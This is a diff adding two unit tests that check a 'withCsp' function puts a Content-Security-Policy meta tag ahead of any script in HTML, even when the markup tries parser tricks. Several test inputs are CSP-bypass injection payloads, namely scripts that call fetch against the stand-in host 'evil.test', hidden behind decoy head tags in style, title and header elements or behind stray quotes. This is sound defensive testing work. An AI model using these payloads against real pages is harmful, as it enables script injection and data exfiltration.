@@ -359,4 +359,40 @@ describe("openArtifactExternally", () => {
     // The fallback URL is CSP-guarded too.
     expect(decodeURIComponent(String(open.mock.calls[0]?.[0]))).toContain("connect-src 'none'");
   });
+
+  it("does not inject CSP inside RAWTEXT/RCDATA or non-head tags like <style>, <title>, or <header>", () => {
+    const cases = [
+      "<style>/*<head>*/</style><script>fetch('https://evil.test')</script>",
+      "<title><head></title><script>fetch('https://evil.test')</script>",
+      "<header><head></header><script>fetch('https://evil.test')</script>",
+      "<html><style>/*<head>*/</style><script>fetch('https://evil.test')</script></html>",
+    ];
+    for (const input of cases) {
+      const out = withCsp(input);
+      const metaPos = out.indexOf('http-equiv="Content-Security-Policy"');
+      const scriptPos = out.indexOf("<script>");
+      expect(metaPos).toBeGreaterThanOrEqual(0);
+      expect(metaPos).toBeLessThan(scriptPos);
+      const firstOpenTag = input.startsWith("<html>") ? out.indexOf("<style>") : out.indexOf("<");
+      if (input.startsWith("<html>")) {
+        expect(metaPos).toBeLessThan(firstOpenTag);
+      } else {
+        expect(out.startsWith('<meta http-equiv="Content-Security-Policy"')).toBe(true);
+      }
+    }
+  });
+
+  it("ignores stray quotes outside HTML5 attribute values so scripts cannot precede CSP", () => {
+    const bareQuote = '<head "><script>fetch("https://evil.test")</script>">';
+    const outBare = withCsp(bareQuote);
+    expect(outBare.indexOf('http-equiv="Content-Security-Policy"')).toBeLessThan(outBare.indexOf("<script>"));
+
+    const unquotedAttr = '<html x=a"><script>fetch("https://evil.test")</script>">';
+    const outUnquoted = withCsp(unquotedAttr);
+    expect(outUnquoted.indexOf('http-equiv="Content-Security-Policy"')).toBeLessThan(outUnquoted.indexOf("<script>"));
+
+    const validQuoted = '<head data-x = "a>b"><title>ok</title></head>';
+    const outQuoted = withCsp(validQuoted);
+    expect(outQuoted.startsWith('<head data-x = "a>b"><meta http-equiv="Content-Security-Policy"')).toBe(true);
+  });
 });
